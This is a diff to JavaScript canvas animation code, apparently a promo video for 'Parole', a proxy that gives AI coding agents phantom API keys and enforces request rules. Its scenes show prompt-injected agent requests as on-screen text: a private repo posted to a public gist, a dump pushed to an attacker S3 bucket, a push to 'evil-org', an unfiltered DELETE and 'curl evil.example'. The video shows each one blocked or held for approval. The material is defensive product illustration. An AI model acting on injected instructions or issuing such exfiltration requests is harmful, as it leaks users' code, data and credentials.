@@ -338,105 +338,152 @@ function brandCorner(t) {
 }
 
 // Diagram positions
-const AG = [330, 640], PR = [960, 640], GH = [1590, 520], EV = [1590, 820];
+const AG = [330, 640], PR = [960, 640], GH = [1590, 640];
 
+// 6.6-9.7: the phantom and the swap, fast
 function sceneProxy(t) {
-  if (t < 6.6 || t > 17.3) return;
-  const out = 1 - seg(t, 16.75, 17.2);
-  // terminal with the phantom
-  const ta = eOut(seg(t, 6.7, 7.2)) * (1 - seg(t, 8.2, 8.7));
-  terminal(t, 390, 300, 1140, 360, ta, "~/projects/acme — parole claude", [
-    { t0: 6.75, text: "parole claude", prefix: "$ ", cps: 22 },
-    { t0: 7.45, text: "● Read(.env)", color: C.glow, cps: 40 },
-    { t0: 7.7, text: "  GITHUB_TOKEN=ghp_parole_Qx7Lm2Vt9Rk4Wp0Zs3Nd8Hc", split: true, color: C.glow, glow: true },
+  if (t < 6.6 || t > 9.8) return;
+  const ta = eOut(seg(t, 6.7, 7.1)) * (1 - seg(t, 7.6, 7.95));
+  terminal(t, 390, 300, 1140, 330, ta, "~/projects/acme — parole claude", [
+    { t0: 6.72, text: "parole claude", prefix: "$ ", cps: 30 },
+    { t0: 7.12, text: "● Read(.env)", color: C.glow, cps: 60 },
+    { t0: 7.28, text: "  GITHUB_TOKEN=ghp_parole_Qx7Lm2Vt9Rk4Wp0Zs3Nd8Hc", split: true, color: C.glow, glow: true },
   ]);
-  const d = eOut(seg(t, 8.4, 9.0)) * out;
-  if (d <= 0) { caption(t, 6.9, 9.6, [[["Your agent only ever sees a ", ""], ["phantom.", "i"]]]); return; }
-  ctx.save(); ctx.globalAlpha = d;
-  // sandbox box
-  const sbFlash = Math.max(0, 1 - Math.abs(t - 15.1) / 0.35) * (t > 14.75 ? 1 : 0);
-  ctx.save(); ctx.setLineDash([12, 10]); ctx.lineWidth = 3;
-  ctx.strokeStyle = sbFlash > 0 ? hexA(C.block, 0.4 + 0.6 * sbFlash) : "rgba(217,191,255,0.35)";
-  if (sbFlash > 0) glowOn(C.block, 40 * sbFlash);
-  rr(AG[0] - 190, AG[1] - 170, 380, 380, 28); ctx.stroke(); glowOff(); ctx.restore();
-  text("sandbox", AG[0] - 170, AG[1] - 186, `400 22px ${MONO}`, C.muted, "left");
-  // wires
-  const evA = eOut(seg(t, 12.3, 12.8));
-  wire(AG[0] + 75, AG[1], PR[0] - 75, PR[1], t, 1);
-  wire(PR[0] + 60, PR[1] - 20, GH[0] - 70, GH[1] + 10, t, 1 - 0.6 * evA);
-  wire(PR[0] + 60, PR[1] + 20, EV[0] - 70, EV[1] - 10, t, evA, hexA(C.block, 0.55));
-  node(AG[0], AG[1], 72, 1, C.glow, "your agent", "Claude Code, Codex…", iconAgent);
-  node(PR[0], PR[1], 78, 1, C.glow, "paroled", "local proxy", iconParole, t > 9.8 && t < 10.8 ? seg(t, 9.95, 10.6) : 0);
-  node(GH[0], GH[1], 68, 1 - 0.55 * evA, C.allow, "api.github.com", "key pinned here", iconApi, t > 11.5 && t < 12.2 ? seg(t, 11.6, 12.1) : 0);
-  node(EV[0], EV[1], 68, evA, C.block, "evil.example", "not pinned", iconEvil);
-  // packet 1: phantom -> swap -> real -> github
-  const PH = "ghp_parole_Qx7L…", RL = "ghp_8fK2mQ9x…";
-  if (t > 9.0 && t < 12.2) {
-    const a1 = seg(t, 9.0, 10.1), a2 = seg(t, 10.6, 11.6);
-    let x, y, lab, col;
-    if (t < 10.1) { const k = eInOut(a1); x = lerp(AG[0] + 75, PR[0] - 20, k); y = AG[1] - 70; lab = PH; col = C.glow; }
-    else if (t < 10.6) { x = PR[0]; y = PR[1] - 120; lab = scramble(PH, RL, seg(t, 10.1, 10.55), t); col = seg(t, 10.1, 10.55) > 0.6 ? C.allow : C.glow; }
-    else { const k = eInOut(a2); x = lerp(PR[0] + 20, GH[0], k); y = lerp(PR[1] - 120, GH[1], k); lab = RL; col = C.allow; }
-    pill(x, y, lab, col, 1 - seg(t, 11.5, 11.65));
-  }
-  checkBadge(GH[0] + 62, GH[1] - 58, 24, seg(t, 11.6, 11.75) * (1 - 0.55 * evA));
-  if (t > 11.6) pill(GH[0], GH[1] - 128, "200 OK", C.allow, seg(t, 11.6, 11.8) * (1 - seg(t, 12.3, 12.6)), 22);
-  // packet 2: phantom to evil -> blocked at paroled (13.6)
-  if (t > 12.6) {
-    const k = eIn(seg(t, 12.65, 13.6));
-    if (t < 13.6) pill(lerp(AG[0] + 75, PR[0] - 10, k), AG[1] + 70, PH, C.glow, 1);
-    else {
-      const u = seg(t, 13.6, 14.5);
-      ctx.save(); ctx.strokeStyle = hexA(C.block, 1 - u); ctx.lineWidth = 6 * (1 - u) + 1; glowOn(C.block, 30);
-      ctx.beginPath(); ctx.arc(PR[0], PR[1], 80 + 260 * eOut(u), 0, 6.283); ctx.stroke(); glowOff(); ctx.restore();
-      const r = rng(42);
-      for (let i = 0; i < 26; i++) {
-        const ang = r() * 6.283, sp = 160 + r() * 420, uu = eOut(u);
-        const x = PR[0] - 70 + Math.cos(ang) * sp * uu, y = AG[1] + 70 + Math.sin(ang) * sp * uu + 300 * u * u;
-        ctx.save(); ctx.globalAlpha = 1 - u; ctx.fillStyle = i % 2 ? C.block : C.glow; ctx.fillRect(x, y, 8, 8); ctx.restore();
-      }
-      pill(PR[0], PR[1] + 240, "403 · phantom blocked", C.block, seg(t, 13.6, 13.75) * (1 - seg(t, 16.6, 16.9)), 24);
+  const d = eOut(seg(t, 7.75, 8.15)) * (1 - seg(t, 9.4, 9.75));
+  if (d > 0) {
+    ctx.save(); ctx.globalAlpha = d;
+    ctx.save(); ctx.setLineDash([12, 10]); ctx.lineWidth = 3; ctx.strokeStyle = "rgba(217,191,255,0.35)";
+    rr(AG[0] - 190, AG[1] - 170, 380, 380, 28); ctx.stroke(); ctx.restore();
+    text("sandbox · no real keys inside", AG[0] - 170, AG[1] - 186, `400 22px ${MONO}`, C.muted, "left");
+    wire(AG[0] + 75, AG[1], PR[0] - 80, PR[1], t, 1);
+    wire(PR[0] + 80, PR[1], GH[0] - 70, GH[1], t, 1);
+    node(AG[0], AG[1], 72, 1, C.glow, "your agent", "Claude Code, Codex…", iconAgent);
+    node(PR[0], PR[1], 78, 1, C.glow, "paroled", "outside the sandbox", iconParole, t > 8.5 && t < 9.2 ? seg(t, 8.6, 9.1) : 0);
+    node(GH[0], GH[1], 68, 1, C.allow, "api.github.com", "TLS 1.3 · X25519MLKEM768", iconApi, t > 9.1 ? seg(t, 9.1, 9.6) : 0);
+    const PH = "ghp_parole_Qx7L…", RL = "ghp_8fK2mQ9x…";
+    if (t > 7.9 && t < 9.25) {
+      let x, lab, col;
+      if (t < 8.6) { x = lerp(AG[0] + 75, PR[0], eInOut(seg(t, 7.9, 8.6))); lab = PH; col = C.glow; }
+      else if (t < 8.9) { x = PR[0]; lab = scramble(PH, RL, seg(t, 8.6, 8.88), t); col = seg(t, 8.6, 8.88) > 0.6 ? C.allow : C.glow; }
+      else { x = lerp(PR[0], GH[0], eInOut(seg(t, 8.9, 9.1))); lab = RL; col = C.allow; }
+      pill(x, AG[1] - 120, lab, col, 1 - seg(t, 9.1, 9.25));
     }
+    checkBadge(GH[0] + 62, GH[1] - 58, 24, seg(t, 9.1, 9.25));
+    ctx.restore();
   }
-  // packet 3: straight out of the sandbox -> hits the wall (15.1)
-  if (t > 14.6 && t < 15.6) {
-    const k = eIn(seg(t, 14.6, 15.1));
-    const x = lerp(AG[0] + 40, AG[0] + 186, k), y = lerp(AG[1] + 40, AG[1] + 150, k);
-    if (t < 15.1) pill(x, y, "curl evil.example", C.block, 1, 20);
-  }
-  pill(AG[0], AG[1] + 262, "no other way out", C.block, seg(t, 15.1, 15.3) * (1 - seg(t, 16.6, 16.9)), 22);
-  ctx.restore();
-  caption(t, 6.9, 9.6, [[["Your agent only ever sees a ", ""], ["phantom.", "i"]]]);
-  caption(t, 9.6, 12.5, [[["Parole swaps in the real key, ", ""], ["only for its own host.", "i"]]]);
-  caption(t, 12.5, 17.1, [[["Anywhere else, it's ", ""], ["worthless.", "p"]]]);
+  caption(t, 6.8, 8.4, [[["Your agent only ever holds a ", ""], ["phantom.", "i"]]]);
+  caption(t, 8.4, 9.7, [[["The real key is swapped in ", ""], ["outside the sandbox.", "i"]]]);
 }
 
-function sceneApprove(t) {
-  if (t < 16.9 || t > 23.4) return;
-  const out = 1 - seg(t, 22.85, 23.2);
-  const inA = eOut(seg(t, 17.0, 17.6));
+// 9.6-14.2: right host, wrong request
+function sceneL7(t) {
+  if (t < 9.55 || t > 14.3) return;
+  const out = 1 - seg(t, 13.9, 14.2);
   ctx.save(); ctx.globalAlpha = out;
-  // request card
+  // the request
+  const ra = eOut(seg(t, 9.65, 10.05)) * (1 - seg(t, 11.95, 12.2));
+  const rx = 150, ry = 300, rw = 980, rh = 470;
+  const REQ = [
+    ["POST", " https://api.github.com/gists", C.touch],
+    ["Authorization:", " token ghp_parole_Qx7L…", C.muted],
+    ["{", "", C.muted],
+    ['  "public":', " true,", C.ink],
+    ['  "description":', ' "backup",', C.ink],
+    ['  "files": {', ' "acme-core.tar.b64": "H4sIAAAA…" }', C.ink],
+    ["}", "", C.muted],
+  ];
+  if (ra > 0) {
+    ctx.save(); ctx.globalAlpha *= ra; ctx.translate(0, (1 - ra) * 30);
+    glowOn("rgba(0,0,0,.6)", 50); ctx.fillStyle = "rgba(14,10,36,0.93)"; rr(rx, ry, rw, rh, 22); ctx.fill(); glowOff();
+    ctx.strokeStyle = C.line; ctx.lineWidth = 2; ctx.stroke();
+    text("agent → paroled   (prompt-injected)", rx + 36, ry + 50, `400 21px ${MONO}`, C.faint);
+    ctx.font = `400 27px ${MONO}`;
+    REQ.forEach(([a, b, col], i) => {
+      const y = ry + 112 + i * 47;
+      const hl = (i === 0 && t > 11.15) || (i === 3 && t > 11.4) || (i === 5 && t > 11.5);
+      if (hl) { ctx.fillStyle = hexA(C.block, 0.18 * seg(t, 11.15 + (i === 0 ? 0 : 0.25), 11.35 + (i === 0 ? 0 : 0.25))); ctx.fillRect(rx + 20, y - 32, rw - 40, 44); }
+      ctx.fillStyle = i === 0 ? C.touch : C.glow; ctx.fillText(a, rx + 36, y);
+      ctx.fillStyle = hl && i ? C.block : col; ctx.fillText(b, rx + 36 + ctx.measureText(a).width, y);
+    });
+    // Parole's scan beam
+    if (t > 11.1 && t < 11.65) {
+      const by = lerp(ry + 70, ry + rh - 20, eInOut(seg(t, 11.1, 11.6)));
+      ctx.save(); glowOn(C.pink, 30); ctx.fillStyle = hexA(C.pink, 0.9); ctx.fillRect(rx + 10, by, rw - 20, 3); glowOff();
+      const g = ctx.createLinearGradient(0, by - 90, 0, by); g.addColorStop(0, hexA(C.pink, 0)); g.addColorStop(1, hexA(C.pink, 0.16));
+      ctx.fillStyle = g; ctx.fillRect(rx + 10, by - 90, rw - 20, 90); ctx.restore();
+    }
+    ctx.restore();
+  }
+  // two verdict lanes
+  const lx = 1230;
+  const l1 = eOut(seg(t, 10.0, 10.35)) * (1 - seg(t, 11.95, 12.2));
+  if (l1 > 0) {
+    ctx.save(); ctx.globalAlpha *= l1;
+    text("a hostname proxy", lx, 360, `400 24px ${MONO}`, C.muted);
+    text("host = api.github.com  ✓", lx, 408, `500 28px ${MONO}`, C.ink);
+    if (t > 10.6) {
+      const u = eBack(seg(t, 10.6, 10.8));
+      ctx.save(); ctx.translate(lx + 150, 470); ctx.scale(u, u); pill(0, 0, "200 · forwarded", C.allow, 1, 24); ctx.restore();
+      text("your private repo is now a public gist", lx, 540, `italic 400 30px ${SERIF}`, C.block, "left", seg(t, 10.75, 10.95));
+    }
+    ctx.restore();
+  }
+  const l2 = eOut(seg(t, 11.0, 11.3)) * (1 - seg(t, 11.95, 12.2));
+  if (l2 > 0) {
+    ctx.save(); ctx.globalAlpha *= l2;
+    mark(lx + 18, 638, 1.4, 1);
+    text("parole", lx + 50, 646, `400 24px ${MONO}`, C.glow);
+    text("method · path · tenant · body", lx, 694, `500 26px ${MONO}`, C.ink);
+    if (t > 11.6) {
+      const u = eBack(seg(t, 11.6, 11.8));
+      ctx.save(); ctx.translate(lx + 210, 758); ctx.scale(u, u); pill(0, 0, "403 · gist exfiltration blocked", C.block, 1, 24); ctx.restore();
+    }
+    ctx.restore();
+  }
+  // more of the same, on the beat
+  const ROWS = [
+    [12.1, "PUT  s3.amazonaws.com/attacker-drop/dump.sql", "blocked · not your bucket", C.block],
+    [12.6, "git push github.com/evil-org/acme-core", "blocked · org not allowed", C.block],
+    [13.1, "DELETE supabase.co/rest/v1/users   (no filter)", "waits for Touch ID", C.touch],
+    [13.6, "POST api.stripe.com/v1/refunds   $50,000", "waits for your key", C.touch],
+  ];
+  ROWS.forEach(([t0, req, verdict, col], i) => {
+    const a = eOut(seg(t, t0, t0 + 0.25));
+    if (a <= 0) return;
+    const y = 340 + i * 130, x = 150 + (1 - a) * -60;
+    ctx.save(); ctx.globalAlpha *= a;
+    ctx.fillStyle = "rgba(14,10,36,0.9)"; rr(x, y, 1620, 96, 18); ctx.fill();
+    ctx.strokeStyle = hexA(col, 0.4); ctx.lineWidth = 2; ctx.stroke();
+    text(req, x + 36, y + 59, `400 28px ${MONO}`, C.ink);
+    pill(x + 1620 - 220, y + 48, verdict, col, 1, 22);
+    ctx.restore();
+  });
+  ctx.restore();
+  caption(t, 9.7, 11.1, [[["Other key proxies only check the ", ""], ["host.", "i"]]]);
+  caption(t, 11.1, 14.1, [[["Parole reads the ", ""], ["whole request.", "p"]]]);
+}
+
+// 14.1-17.7: taint, then a hardware key
+function sceneApprove(t) {
+  if (t < 14.0 || t > 17.8) return;
+  const out = 1 - seg(t, 17.3, 17.65);
+  const inA = eOut(seg(t, 14.1, 14.55));
+  const TOUCH = 16.1;
+  ctx.save(); ctx.globalAlpha = out;
   const cx = 230, cy = 330 + (1 - inA) * 60, cw = 700, ch = 440;
   ctx.save(); ctx.globalAlpha *= inA;
   glowOn("rgba(0,0,0,.6)", 50); ctx.fillStyle = C.panel; rr(cx, cy, cw, ch, 26); ctx.fill(); glowOff();
   ctx.strokeStyle = C.line; ctx.lineWidth = 2; ctx.stroke();
-  text("your agent → api.stripe.com", cx + 44, cy + 70, `400 24px ${MONO}`, C.muted);
-  text("POST /v1/refunds", cx + 44, cy + 124, `500 32px ${MONO}`, C.ink);
-  text("$4,200.00", cx + 40, cy + 268, `400 132px ${SERIF}`, C.ink);
-  pill(cx + 110, cy + 350, "HIGH", C.touch, 1, 24);
-  const approved = t > 20.6;
-  if (!approved) {
-    const dots = ".".repeat(1 + (Math.floor(t * 3) % 3));
-    text("waiting for you" + dots, cx + 210, cy + 360, `400 26px ${MONO}`, C.muted);
-  } else {
-    const u = eBack(seg(t, 20.6, 20.85));
-    ctx.save(); ctx.translate(cx + 460, cy + 352); ctx.scale(u, u);
-    pill(0, 0, "ALLOWED · 60 s lease", C.allow, 1, 24); ctx.restore();
-  }
+  ctx.fillStyle = hexA(C.block, 0.14); rr(cx + 24, cy + 24, cw - 48, 58, 14); ctx.fill();
+  text("⚠ tainted: agent just read issues/412", cx + 44, cy + 62, `500 23px ${MONO}`, C.block);
+  text("POST api.stripe.com/v1/refunds", cx + 44, cy + 140, `500 28px ${MONO}`, C.ink);
+  text("$4,200.00", cx + 40, cy + 280, `400 132px ${SERIF}`, C.ink);
+  pill(cx + 110, cy + 365, "HIGH", C.touch, 1, 24);
+  const approved = t > TOUCH;
+  if (!approved) text("waiting for you" + ".".repeat(1 + (Math.floor(t * 3) % 3)), cx + 210, cy + 374, `400 26px ${MONO}`, C.muted);
+  else { const u = eBack(seg(t, TOUCH, TOUCH + 0.25)); ctx.save(); ctx.translate(cx + 460, cy + 366); ctx.scale(u, u); pill(0, 0, "ALLOWED · 60 s lease", C.allow, 1, 24); ctx.restore(); }
   ctx.restore();
-  // approval sheet
-  const sIn = eOut(seg(t, 17.7, 18.3));
+  const sIn = eOut(seg(t, 14.45, 14.9));
   const sx = 1030, sy = 290 + (1 - sIn) * 120, sw = 660, sh = 520;
   ctx.save(); ctx.globalAlpha *= sIn;
   glowOn("rgba(217,191,255,.25)", 70); ctx.fillStyle = "rgba(30,24,64,0.96)"; rr(sx, sy, sw, sh, 30); ctx.fill(); glowOff();
@@ -444,31 +491,24 @@ function sceneApprove(t) {
   mark(sx + 74, sy + 74, 2.4, 1);
   text("Parole", sx + 116, sy + 86, `700 32px ${SANS}`, C.ink);
   text("Touch your security key to allow:", sx + 44, sy + 168, `400 28px ${SANS}`, C.muted);
-  text("Refund $4,200.00  ·  high", sx + 44, sy + 212, `600 30px ${SANS}`, C.ink);
-  // the key
-  const kx = sx + sw / 2, ky = sy + 360;
-  const touched = seg(t, 20.45, 20.6);
-  const pulse = (t * 1.6) % 1;
-  ctx.save();
+  text("Refund $4,200.00  ·  high  ·  FIDO2", sx + 44, sy + 212, `600 30px ${SANS}`, C.ink);
+  const kx = sx + sw / 2, ky = sy + 360, touched = seg(t, TOUCH - 0.15, TOUCH), pulse = (t * 1.6) % 1;
   if (!approved) { ctx.strokeStyle = hexA(C.touch, 0.6 * (1 - pulse)); ctx.lineWidth = 3; ctx.beginPath(); ctx.arc(kx + 70, ky, 40 + 50 * pulse, 0, 6.283); ctx.stroke(); }
   glowOn(C.touch, 30); ctx.fillStyle = "#24203a"; rr(kx - 150, ky - 46, 300, 92, 22); ctx.fill(); glowOff();
   ctx.strokeStyle = "rgba(255,255,255,.18)"; ctx.lineWidth = 2; ctx.stroke();
   ctx.fillStyle = "#3a3556"; rr(kx - 200, ky - 22, 56, 44, 6); ctx.fill();
   glowOn(approved ? C.allow : C.touch, 40 + 60 * touched); ctx.fillStyle = approved ? C.allow : C.touch;
   ctx.beginPath(); ctx.arc(kx + 70, ky, 26 + 6 * touched, 0, 6.283); ctx.fill(); glowOff();
-  ctx.restore();
-  // finger tap
-  if (t > 19.9 && t < 20.9) {
-    const u = seg(t, 19.9, 20.45), v = seg(t, 20.6, 20.9);
+  if (t > TOUCH - 0.7 && t < TOUCH + 0.3) {
+    const u = seg(t, TOUCH - 0.7, TOUCH - 0.15), v = seg(t, TOUCH, TOUCH + 0.3);
     ctx.save(); ctx.globalAlpha *= (1 - v) * 0.9; ctx.fillStyle = "rgba(255,226,200,0.85)";
     ctx.beginPath(); ctx.ellipse(kx + 70 + (1 - eOut(u)) * 120, ky + 4 - (1 - eOut(u)) * 140, 34, 42, 0.3, 0, 6.283); ctx.fill(); ctx.restore();
   }
-  if (approved) { checkBadge(sx + sw - 70, sy + 70, 30, seg(t, 20.6, 20.75)); text("Approved", sx + sw - 120, sy + 82, `600 28px ${SANS}`, C.allow, "right", seg(t, 20.6, 20.8)); }
+  if (approved) { checkBadge(sx + sw - 70, sy + 70, 30, seg(t, TOUCH, TOUCH + 0.15)); text("Approved", sx + sw - 120, sy + 82, `600 28px ${SANS}`, C.allow, "right", seg(t, TOUCH, TOUCH + 0.2)); }
   ctx.restore();
-  // severity ladder
-  const lv = [["low", "Touch ID", C.allow], ["medium", "Touch ID", C.glow], ["high", "security key", C.touch], ["critical", "key + password", C.pink]];
+  const lv = [["low", "Touch ID", C.allow], ["medium", "Touch ID", C.glow], ["high", "FIDO2 key", C.touch], ["critical", "key + TOTP", C.pink]];
   lv.forEach(([n, f, col], i) => {
-    const a = eOut(seg(t, 21.1 + i * 0.25, 21.4 + i * 0.25));
+    const a = eOut(seg(t, 16.35 + i * 0.15, 16.6 + i * 0.15));
     if (a <= 0) return;
     const x = 300 + i * 440, y = 925 - (1 - a) * 30;
     ctx.save(); ctx.globalAlpha *= a; glowOn(col, 24); ctx.fillStyle = "rgba(18,12,44,.95)"; rr(x - 190, y - 46, 380, 92, 46); ctx.fill();
@@ -476,30 +516,117 @@ function sceneApprove(t) {
     text(n, x, y - 6, `600 26px ${SANS}`, col, "center"); text(f, x, y + 28, `400 22px ${MONO}`, C.muted, "center"); ctx.restore();
   });
   ctx.restore();
-  caption(t, 17.1, 20.0, [[["Risky calls ", ""], ["wait for you.", "i"]]]);
-  caption(t, 20.0, 23.1, [[["Touch ID, a password or a security key. ", ""], ["You choose.", "i"]]], 175, 70);
+  caption(t, 14.2, 16.1, [[["Read something untrusted? Risky calls ", ""], ["wait for you.", "i"]]], 175, 70);
+  caption(t, 16.1, 17.6, [[["Touch ID, FIDO2 or TOTP, ", ""], ["per severity.", "i"]]], 175, 70);
 }
 
-function sceneProof(t) {
-  if (t < 22.9 || t > 26.7) return;
-  const out = 1 - seg(t, 26.35, 26.6);
-  const rows = [
-    [23.1, () => `${Math.round(77 * eOut(seg(t, 23.1, 23.65)))}/77`, "credential-theft attacks blocked, out of the box", C.allow],
-    [24.1, () => `${Math.round(62 * eOut(seg(t, 24.1, 24.6)))}/62`, "live sandbox-escape checks passed", C.glow],
-    [25.1, () => scramble("           ", "ML-KEM-1024", seg(t, 25.1, 25.6), t), "post-quantum vault · ML-DSA-87 signed audit log", C.pink],
-  ];
+// 17.6-22.7: harvest now, decrypt later
+function lattice(t, a) {
+  if (a <= 0) return;
+  ctx.save(); ctx.globalAlpha = a;
+  const cx = W / 2, cy = H / 2 + 60, ang = t * 0.12, sk = 0.35;
+  const P = (i, j) => { const u = i * 70, v = j * 70; return [cx + u * Math.cos(ang) - v * Math.sin(ang) + sk * v, cy + (u * Math.sin(ang) + v * Math.cos(ang)) * 0.55]; };
+  ctx.lineWidth = 1;
+  for (let i = -16; i <= 16; i++) for (let j = -12; j <= 12; j++) {
+    const [x, y] = P(i, j);
+    if (x < -50 || x > W + 50 || y < -50 || y > H + 50) continue;
+    const h = hash(i * 31 + j * 17);
+    const tw = 0.3 + 0.7 * Math.max(0, Math.sin(t * 2 + h * 6.28));
+    ctx.fillStyle = hexA(h > 0.85 ? C.pink : C.glow, 0.35 * tw); ctx.beginPath(); ctx.arc(x, y, 2.2, 0, 6.283); ctx.fill();
+    if (h > 0.6) { const [x2, y2] = P(i + 1, j); ctx.strokeStyle = hexA(C.glow, 0.08 * tw); ctx.beginPath(); ctx.moveTo(x, y); ctx.lineTo(x2, y2); ctx.stroke(); }
+    if (h < 0.3) { const [x2, y2] = P(i, j + 1); ctx.strokeStyle = hexA(C.glow, 0.08 * tw); ctx.beginPath(); ctx.moveTo(x, y); ctx.lineTo(x2, y2); ctx.stroke(); }
+  }
+  ctx.restore();
+}
+
+function sceneQuantum(t) {
+  if (t < 17.5 || t > 22.8) return;
+  const out = 1 - seg(t, 22.35, 22.7);
+  lattice(t, seg(t, 17.6, 18.4) * out * 0.9);
   ctx.save(); ctx.globalAlpha = out;
-  rows.forEach(([t0, num, sub, col], i) => {
-    const a = eOut(seg(t, t0, t0 + 0.35));
-    if (a <= 0) return;
-    const y = 420 + i * 200, x = 900 - (1 - a) * 80;
+  const tx = 130, ty = 300, tw = 1000, th = 560;
+  const ta = eOut(seg(t, 17.7, 18.1));
+  terminal(t, tx, ty + (1 - ta) * 30, tw, th, ta, "parole pq scan", [{ t0: 17.75, text: "parole pq scan", prefix: "$ ", cps: 40 }], 26);
+  const HOSTS = [
+    ["api.anthropic.com", "X25519MLKEM768", true],
+    ["api.openai.com", "X25519MLKEM768", true],
+    ["s3.amazonaws.com", "X25519MLKEM768", true],
+    ["api.github.com", "X25519", false],
+    ["api.stripe.com", "X25519", false],
+    ["slack.com", "X25519", false],
+  ];
+  ctx.save(); ctx.globalAlpha *= ta;
+  HOSTS.forEach(([h, kex, pq], i) => {
+    const t0 = 18.2 + i * 0.22;
+    if (t < t0) return;
+    const y = ty + 52 + 44 + 1.6 * 26 + i * 62 + 20;
+    const a = seg(t, t0, t0 + 0.12);
     ctx.save(); ctx.globalAlpha *= a;
-    glowOn(col, 34); text(num(), x, y, `400 140px ${SERIF}`, col, "right"); glowOff();
-    text(sub, 970, y - 40, `400 36px ${SANS}`, C.ink);
+    text(h, tx + 34, y, `400 26px ${MONO}`, C.ink);
+    text(t < t0 + 0.2 ? scramble("", kex, seg(t, t0, t0 + 0.2), t) : kex, tx + 380, y, `400 26px ${MONO}`, pq ? C.allow : C.block);
+    pill(tx + 830, y - 9, pq ? "post-quantum" : "harvestable", pq ? C.allow : C.block, seg(t, t0 + 0.2, t0 + 0.3), 20);
     ctx.restore();
   });
   ctx.restore();
-  caption(t, 23.0, 26.5, [[["Tested, ", ""], ["not promised.", "i"]]], 175, 70);
+  const CHIPS = [
+    [20.6, "VAULT", "ML-KEM-1024 + X25519"],
+    [21.1, "AUDIT LOG", "ML-DSA-87 signed chain"],
+    [21.6, "UPSTREAM TLS", "SecP384r1MLKEM1024"],
+    [22.1, "LOCAL CA", "ECDSA P-384 · SHA-384"],
+  ];
+  CHIPS.forEach(([t0, k, v], i) => {
+    const u = seg(t, t0, t0 + 0.22);
+    if (u <= 0) return;
+    const x = 1200, y = 300 + i * 140, s = lerp(1.25, 1, eOut(u));
+    ctx.save(); ctx.globalAlpha *= Math.min(1, u * 2);
+    ctx.translate(x + 300, y + 55); ctx.scale(s, s); ctx.translate(-(x + 300), -(y + 55));
+    glowOn(C.pink, 30 * (1 - u) + 14); ctx.fillStyle = "rgba(24,14,48,0.95)"; rr(x, y, 600, 110, 20); ctx.fill(); glowOff();
+    ctx.strokeStyle = hexA(C.pink, 0.55); ctx.lineWidth = 2; ctx.stroke();
+    text(k, x + 32, y + 42, `600 20px ${MONO}`, C.muted);
+    glowOn(C.pink, 16); text(v, x + 32, y + 84, `500 32px ${MONO}`, C.pink); glowOff();
+    ctx.restore();
+  });
+  ctx.restore();
+  caption(t, 17.75, 20.2, [[["Harvest now. ", ""], ["Decrypt later.", "r"]]]);
+  caption(t, 20.2, 22.6, [[["Parole knows which keys are exposed, ", ""], ["and seals the rest.", "i"]]], 175, 66);
+}
+
+// 22.6-26.6: against the market
+function sceneCompare(t) {
+  if (t < 22.5 || t > 26.7) return;
+  const out = 1 - seg(t, 26.3, 26.6);
+  ctx.save(); ctx.globalAlpha = out;
+  const x0 = 260, c1 = 1260, c2 = 1580, top = 320;
+  const ha = eOut(seg(t, 22.7, 23.0));
+  ctx.save(); ctx.globalAlpha *= ha;
+  text("hostname proxies", c1, top, `400 24px ${MONO}`, C.muted, "center");
+  glowOn(C.glow, 20); text("parole", c2, top, `600 28px ${MONO}`, C.glow, "center"); glowOff();
+  ctx.fillStyle = hexA(C.glow, 0.07); rr(c2 - 140, top - 50, 280, 575, 24); ctx.fill();
+  ctx.restore();
+  const ROWS = [
+    [23.1, "Phantom keys", true],
+    [23.6, "Method · path · tenant · body rules", false],
+    [24.1, "Taint tracking after untrusted reads", false],
+    [24.6, "Touch ID & FIDO2 approvals", false],
+    [25.1, "Post-quantum vault & signed audit", false],
+  ];
+  ROWS.forEach(([t0, label, them], i) => {
+    const a = eOut(seg(t, t0, t0 + 0.25));
+    if (a <= 0) return;
+    const y = top + 90 + i * 100;
+    ctx.save(); ctx.globalAlpha *= a;
+    ctx.strokeStyle = C.line; ctx.lineWidth = 1.5; ctx.beginPath(); ctx.moveTo(x0, y + 40); ctx.lineTo(c2 + 140, y + 40); ctx.stroke();
+    text(label, x0 + (1 - a) * -40, y + 10, `400 40px ${SERIF}`, C.ink);
+    if (them) checkBadge(c1, y, 20, 1, C.muted);
+    else text("—", c1, y + 14, `400 40px ${SANS}`, C.faint, "center");
+    const u = eBack(seg(t, t0 + 0.1, t0 + 0.3));
+    ctx.save(); ctx.translate(c2, y); ctx.scale(u, u); checkBadge(0, 0, 24, 1); ctx.restore();
+    ctx.restore();
+  });
+  const fa = eOut(seg(t, 25.6, 25.9));
+  text(`${Math.round(77 * fa)}/77 credential-theft attacks blocked  ·  ${Math.round(62 * fa)}/62 sandbox-escape checks pass`, W / 2, 925, `500 28px ${MONO}`, C.allow, "center", fa);
+  ctx.restore();
+  caption(t, 22.7, 26.5, [[["Not another ", ""], ["key proxy.", "i"]]]);
 }
 
 function sceneEnd(t) {
@@ -528,7 +655,7 @@ function renderFrame(t) {
   ctx.clearRect(0, 0, W, H);
   // camera: slow push-in, small shake on impacts
   const shake = (at, dur, amp) => { const u = seg(t, at, at + dur); return u > 0 && u < 1 ? (1 - u) * amp : 0; };
-  const sh = shake(5.62, 0.35, 14) + shake(13.6, 0.3, 10) + shake(15.1, 0.25, 6) + shake(26.65, 0.4, 12);
+  const sh = shake(5.62, 0.35, 14) + shake(11.6, 0.3, 10) + shake(12.1, 0.2, 5) + shake(12.6, 0.2, 5) + shake(17.6, 0.3, 8) + shake(26.65, 0.4, 12);
   const zoom = 1 + 0.025 * Math.sin(t * 0.21);
   ctx.translate(W / 2 + (hash(frame) - 0.5) * sh, H / 2 + (hash(frame + 99) - 0.5) * sh); ctx.scale(zoom, zoom); ctx.translate(-W / 2, -H / 2);
 
@@ -540,14 +667,16 @@ function renderFrame(t) {
   sceneProblem(t);
   sceneLogo(t);
   sceneProxy(t);
+  sceneL7(t);
   sceneApprove(t);
-  sceneProof(t);
+  sceneQuantum(t);
+  sceneCompare(t);
   sceneEnd(t);
   brandCorner(t);
   ctx.restore();
 
-  glitch(t, Math.max(0, 1 - Math.abs(t - 5.05) / 0.2) + 0.7 * Math.max(0, 1 - Math.abs(t - 13.62) / 0.1) + Math.max(0, 1 - Math.abs(t - 26.5) / 0.15), frame);
-  flash(t, 5.6, 0.35); flash(t, 20.6, 0.3, "#f6e3b0", 0.35); flash(t, 26.6, 0.45);
+  glitch(t, Math.max(0, 1 - Math.abs(t - 5.05) / 0.2) + 0.7 * Math.max(0, 1 - Math.abs(t - 11.62) / 0.1) + 0.8 * Math.max(0, 1 - Math.abs(t - 17.62) / 0.15) + Math.max(0, 1 - Math.abs(t - 26.5) / 0.15), frame);
